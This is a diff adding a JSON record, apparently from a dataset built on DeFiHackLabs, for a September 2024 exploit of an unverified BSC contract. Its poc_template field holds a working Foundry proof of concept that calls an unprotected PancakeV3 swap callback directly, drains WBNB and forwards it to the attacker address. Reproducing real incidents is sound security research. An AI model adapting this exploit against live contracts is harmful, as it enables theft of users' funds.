@@ -1,0 +1,26 @@
+{
+  "id": "defihack_20240901_unverified76",
+  "slug": "unverified766a_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "unverified_766a",
+  "attack_date": "2024-09-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Vulnerable Contract Code : https:bscscan.com/address/0x766a0936ff0ad045d39871846194edbd5df63a58 @Analysis",
+  "poc_template": "// SPDX-License-Identifier: MIT\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"../interface.sol\";\n\n// @KeyInfo - Total Lost : 100 USD\n// Attacker : https://bscscan.com/address/0xba35d089addac99a8e7bcd1a25712b1702623ae3\n// Attack Contract : https://bscscan.com/address/0xd310431e98412eb9a7c66808478bf08fdea81e2a\n// Vulnerable Contract : https://bscscan.com/address/0x766a0936ff0ad045d39871846194edbd5df63a58\n// Attack Tx : https://app.blocksec.com/explorer/tx/bsc/0x73d459ad3c926f5247a2018197d13b2a0acbc1fc46e1e54525c210a46130a56b\n\n// @Info\n// Vulnerable Contract Code : https://bscscan.com/address/0x766a0936ff0ad045d39871846194edbd5df63a58\n// @Analysis\n\n// Post-mortem : https://x.com/TenArmorAlert/status/1836339028616188321\n// Twitter Guy : https://x.com/TenArmorAlert/status/1836339028616188321\n// Hacking God : N/A\n\naddress constant wbnb = 0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c;\naddress constant addr1 = 0x766a0936FF0aD045d39871846194eDBd5DF63a58;\naddress constant attacker = 0xbA35D089adDaC99A8e7BcD1a25712B1702623Ae3;\naddress constant addr2 = 0x71cd31a564FF30ba61d7167a02Babc1484034E84;\n\ncontract ContractTest is Test {\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", 42357807);\n        deal(attacker, 3.52e-15 ether);\n    }\n    \n    function testPoC() public {\n        emit log_named_decimal_uint(\"before attack: balance of attacker\", address(attacker).balance, 18);\n        vm.startPrank(attacker, attacker);\n        AttackerC attC = new AttackerC();\n        attC.attack{value: 3.52e-15 ether}();\n        vm.stopPrank();\n        emit log_named_decimal_uint(\"after attack: balance of attacker\", address(attacker).balance, 18);\n        emit log_named_decimal_uint(\"after attack: balance of address(attC)\", IERC20(0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c).balanceOf(address(attC)), 18);\n    }\n}\n\n// 0xD310431E98412Eb9a7c66808478bF08fdea81E2a\ncontract AttackerC {\n    function attack() public payable {\n        int256 amount0Delta = -247659866327218868765;\n        int256 amount1Delta = int256(int(51156128500000 * 3600));\n        bytes memory data = abi.encode(address(this), addr1);\n\n        bytes4 sel = bytes4(keccak256(\"pancakeV3SwapCallback(int256,int256,bytes)\"));\n        (bool ok, ) = addr2.call(abi.encodeWithSelector(sel, amount0Delta, amount1Delta, data));\n        require(ok, \"callback failed\");\n\n        withdraw();\n\n        (bool s, ) = attacker.call{value:address(this).balance}(\"\");\n    }\n  \n    function withdraw() public {\n        uint bal = IERC20(wbnb).balanceOf(address(this));\n        if (bal > 1) {\n            // Use call to avoid explicit conversion error\n            (bool ok, ) = wbnb.call(abi.encodeWithSignature(\"withdraw(uint256)\", bal - 1));\n            require(ok, \"withdraw failed\");\n        }\n    }\n\n    function token1() external pure returns (address) {\n        return wbnb;\n    }\n\n    // fallback as per trace: no logic\n    fallback() external payable { }\n    receive() external payable { }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2024-09/unverified_766a_exp.sol",
+    "is_unlisted": true,
+    "lost_amount": "100 USD",
+    "references": [
+      "https://x.com/TenArmorAlert/status/1836339028616188321"
+    ]
+  }
+}
